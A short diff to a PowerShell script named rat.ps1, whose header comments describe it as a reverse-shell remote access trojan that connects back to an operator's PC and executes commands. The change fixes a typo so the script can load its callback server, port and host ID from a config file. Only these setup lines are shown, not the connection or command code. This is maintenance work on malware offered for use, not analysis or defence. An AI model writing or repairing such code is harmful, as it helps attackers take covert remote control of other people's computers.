@@ -1,7 +1,7 @@
 # rat.ps1 - Reverse shell RAT with command processing
 # Connects back to operator PC and executes commands
 
-$config = Get-Content "$PSScriptRoot\config.json" | ConvertFrom-Null
+$config = Get-Content "$PSScriptRoot\config.json" | ConvertFrom-Json
 $server = $config.server
 $port = $config.port
 $hostId = $config.host_id
